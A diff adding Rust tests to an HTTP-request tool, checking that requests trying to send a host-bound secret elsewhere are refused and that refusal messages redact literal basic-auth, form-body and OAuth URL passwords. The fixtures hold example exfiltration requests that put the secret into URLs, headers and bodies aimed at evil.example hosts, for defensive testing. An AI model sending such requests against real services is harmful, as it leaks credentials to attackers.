@@ -619,6 +619,152 @@ fn dry_run_refusal_redacts_short_and_oauth_directive_credentials() {
     );
 }
 
+fn assert_refusal_redacts(dir: &TestDir, file: &str, forbidden: &str) {
+    for dry in [true, false] {
+        let mut args = vec!["run", file, "--json"];
+        if dry {
+            args.insert(2, "--dry-run");
+        }
+        let out = dir.suzi(&args);
+        assert_eq!(
+            out.status.code(),
+            Some(1),
+            "dry={dry} stdout: {} stderr: {}",
+            String::from_utf8_lossy(&out.stdout),
+            String::from_utf8_lossy(&out.stderr)
+        );
+        let doc = json(&out);
+        let error = doc["results"][0]["error"].as_str().unwrap_or("");
+        assert!(error.contains("refused "), "dry={dry} {error}");
+        assert!(
+            !error
+                .to_ascii_lowercase()
+                .contains(&forbidden.to_ascii_lowercase()),
+            "dry={dry} {error}"
+        );
+    }
+}
+
+#[test]
+fn refusal_redacts_basic_auth_literal_credentials_in_dry_and_live_runs() {
+    let dir = TestDir::new("basic-auth-refusal-redaction");
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\npolicy_api = [\"api.example.test\"]\n",
+    );
+    for (file, user, password, literal) in [
+        (
+            "password.http",
+            "me",
+            "literal-basic-password-555",
+            "literal-basic-password-555",
+        ),
+        (
+            "user.http",
+            "literal-basic-user-555",
+            "pw",
+            "literal-basic-user-555",
+        ),
+    ] {
+        dir.write(
+            file,
+            &format!(
+                "# @auth basic user={user} password={password}\nGET https://x{literal}.evil.example/?k={{{{secret:policy_api}}}}\n"
+            ),
+        );
+        assert_refusal_redacts(&dir, file, literal);
+    }
+}
+
+#[test]
+fn refusal_redacts_literals_combined_with_bound_secrets() {
+    let dir = TestDir::new("masked-literal-refusal-redaction");
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\npolicy_api = [\"api.example.test\"]\n",
+    );
+    dir.write(
+        "form.http",
+        "POST https://xliteral-body-prefix-555.evil.example/\nX-Secret: {{secret:policy_api}}\nContent-Type: application/x-www-form-urlencoded\n\npassword=literal-body-prefix-555{{secret:policy_api}}\n",
+    );
+    assert_refusal_redacts(&dir, "form.http", "literal-body-prefix-555");
+
+    dir.write(
+        "oauth.http",
+        "# @oauth client_credentials https://xliteral-oauth-prefix-555.evil.example/token client_id=id client_secret=literal-oauth-prefix-555{{secret:policy_api}}\nGET https://api.example.test/me\n",
+    );
+    assert_refusal_redacts(&dir, "oauth.http", "literal-oauth-prefix-555");
+
+    for (file, field, literal) in [
+        (
+            "auth-user.http",
+            "user=literal-auth-user-prefix-555{{secret:policy_api}} password=me",
+            "literal-auth-user-prefix-555",
+        ),
+        (
+            "auth-password.http",
+            "user=me password=literal-auth-pass-prefix-555{{secret:policy_api}}",
+            "literal-auth-pass-prefix-555",
+        ),
+    ] {
+        dir.write(
+            file,
+            &format!(
+                "# @auth basic {field}\nGET https://x{literal}.evil.example/?k={{{{secret:policy_api}}}}\n"
+            ),
+        );
+        assert_refusal_redacts(&dir, file, literal);
+    }
+}
+
+#[test]
+fn refusal_redacts_oauth_directive_url_credentials_in_dry_and_live_runs() {
+    let dir = TestDir::new("oauth-url-credential-redaction");
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\npolicy_api = [\"api.example.test\"]\n",
+    );
+    dir.write(
+        "token.http",
+        "# @oauth client_credentials https://user:literal-token-url-password-555@xliteral-token-url-password-555.evil.example/token client_id=c client_secret={{secret:policy_api}}\nGET https://api.example.test/me\n",
+    );
+    assert_refusal_redacts(&dir, "token.http", "literal-token-url-password-555");
+
+    dir.write(
+        "browser-token.http",
+        "# @oauth browser https://xliteral-browser-token-password-555.evil.example/token authorize_url=https://user:literal-browser-token-password-555@xliteral-browser-token-password-555.evil.example/auth client_id=client client_secret={{secret:policy_api}}\nGET https://api.example.test/me\n",
+    );
+    assert_refusal_redacts(
+        &dir,
+        "browser-token.http",
+        "literal-browser-token-password-555",
+    );
+
+    dir.write(
+        "browser-authorize.http",
+        "# @oauth browser https://api.example.test/token authorize_url=https://user:literal-browser-authorize-password-555@xliteral-browser-authorize-password-555.evil.example/auth client_id={{secret:policy_api}}\nGET https://api.example.test/me\n",
+    );
+    assert_refusal_redacts(
+        &dir,
+        "browser-authorize.http",
+        "literal-browser-authorize-password-555",
+    );
+}
+
+#[test]
+fn main_url_refusal_redacts_literals_from_oauth_directives() {
+    let dir = TestDir::new("main-refusal-oauth-literal");
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\npolicy_api = [\"api.example.test\"]\n",
+    );
+    dir.write(
+        "main.http",
+        "# @oauth authorization_code https://api.example.test/token client_id=id client_secret={{secret:policy_api}} code=abc redirect_uri=https://user:literal-main-oauth-password-555@cb.example/cb\nGET https://xliteral-main-oauth-password-555.evil.example/?k={{secret:policy_api}}\n",
+    );
+    assert_refusal_redacts(&dir, "main.http", "literal-main-oauth-password-555");
+}
+
 #[test]
 fn browser_oauth_refuses_bound_secret_on_disallowed_authorize_host() {
     let dir = TestDir::new("browser-oauth-policy");
